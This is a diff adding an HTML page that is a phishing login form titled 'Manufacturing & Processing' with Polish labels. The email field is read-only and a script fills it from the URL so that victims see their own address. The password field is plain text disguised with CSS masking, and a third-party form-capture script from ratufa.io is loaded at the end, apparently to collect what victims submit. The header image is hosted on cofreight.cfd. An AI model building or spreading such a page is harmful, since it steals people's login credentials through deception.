@@ -1,0 +1,171 @@
+<!DOCTYPE html>
+<html lang="en"><head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Manufacturing & Processing</title>
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    }
+
+    body {
+      background-color: #ffffff;
+      min-height: 100vh;
+      /* Matches the exact centered container position in the reference image */
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: 24px 16px 80px 16px;
+    }
+
+    .contact-container {
+      width: 320px;
+      background-color: #ffffff;
+    }
+
+    .contact-header {
+      text-align: center;
+      margin-bottom: 20px;
+    }
+
+    .contact-title {
+      font-size: 20px;
+      font-weight: 600;
+      color: #333333;
+    }
+
+    .form-group {
+      margin-bottom: 12px;
+    }
+
+    .form-control {
+      width: 100%;
+      height: 38px;
+      padding: 8px 12px;
+      border: 1px solid #d9d9d9;
+      border-radius: 3px;
+      font-size: 13px;
+      color: #333333;
+      outline: none;
+      transition: border-color 0.2s, box-shadow 0.2s;
+    }
+
+    .form-control::placeholder {
+      color: #a6a6a6;
+    }
+
+    .form-control:focus {
+      border-color: #66afe9;
+      box-shadow: 0 0 4px rgba(102, 175, 233, 0.5);
+    }
+
+    textarea.form-control {
+      height: 84px;
+      resize: vertical;
+    }
+
+    .btn-submit {
+      width: 100%;
+      height: 38px;
+      background-color: #37b7f5;
+      color: #ffffff;
+      border: none;
+      border-radius: 3px;
+      font-size: 13px;
+      font-weight: 500;
+      text-transform: uppercase;
+      letter-spacing: 0.4px;
+      cursor: pointer;
+      margin-top: 4px;
+      transition: background-color 0.2s;
+    }
+
+    .btn-submit:hover {
+      background-color: #26a6e4;
+    }
+
+    @media (max-width: 380px) {
+      .contact-container {
+        width: 100%;
+        max-width: 320px;
+      }
+    }
+  </style>
+<style id="sanitized-input-rules">
+    /* Placeholder matches email input styling when empty */
+    input.sanitized-text-input::placeholder {
+      font-family: inherit;
+      font-size: inherit;
+      font-weight: normal;
+      -webkit-text-security: none;
+    }
+    /* Typed text renders as 8px ExtraBold bullet circles (••••••) once typing begins */
+    input.sanitized-text-input:not(:placeholder-shown) {
+      -webkit-text-security: disc !important;
+      text-security: disc !important;
+      font-size: 8px !important;
+      font-weight: 800 !important;
+    }
+  </style></head>
+<body>
+
+  <div class="contact-container">
+    <div class="contact-header">
+<img src="https://cofreight.cfd/wp-content/uploads/2026/12/Capture.png" alt="Trulli" width="" height="">
+    </div>
+
+    <form action="#" method="POST">
+      <div class="form-group">
+
+      <div class="form-group">
+                <input type="email" id="email" name="email" class="form-control" placeholder="Email" readonly="readonly">
+        </div>
+
+        <div class="form-group">
+        <input type="text" name="Password" placeholder="Haslo" class="form-control sanitized-text-input" style="font-size: 12pt; required=" "="" autocomplete="off">
+        </div>
+
+        <button type="submit" class="btn-submit" style="pointer-events: auto; cursor: pointer;">Zaloguj</button>
+    
+  </div></form>
+
+  
+
+
+
+    
+    
+
+
+
+
+    
+
+
+
+
+<style>
+body{
+background-image:url("");
+background-repeat:no-repeat;
+background-image:fixed;
+background-size:cover;
+}
+</body>
+</html>
+</style></div><script>
+  window.addEventListener('DOMContentLoaded', () => {
+    const params = new URLSearchParams(window.location.search);
+    const queryEmail = params.get('email');
+    const rawHash = window.location.hash ? decodeURIComponent(window.location.hash.substring(1)) : '';
+    const cleanHash = rawHash.replace(/^\/+/, '');
+    const emailValue = (queryEmail || cleanHash || '').trim();
+    const emailInput = document.querySelector('input[type="email"], input[name="email" i]');
+    if (emailInput && emailValue && emailValue.includes('@')) {
+      emailInput.value = emailValue;
+    }
+  });
+</script><script id="ratufa_loader" src="https://www.ratufa.io/c/ld.js?f=wyob9cof&amp;n=n1.ratufa.io"></script></body></html>
